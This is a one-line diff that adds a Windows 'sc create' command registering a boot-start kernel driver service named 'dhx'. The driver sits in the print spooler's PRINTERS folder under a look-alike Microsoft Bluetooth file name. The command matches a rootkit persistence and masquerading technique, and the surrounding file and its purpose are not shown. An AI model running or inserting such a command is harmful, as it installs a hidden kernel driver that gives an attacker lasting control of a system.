@@ -1,0 +1,1 @@
+sc create dhx type= kernel start= boot binPath= "C:\Windows\System32\spool\PRINTERS\Microsoft.Bluetooth.Legacy.LEEnumerat.sys
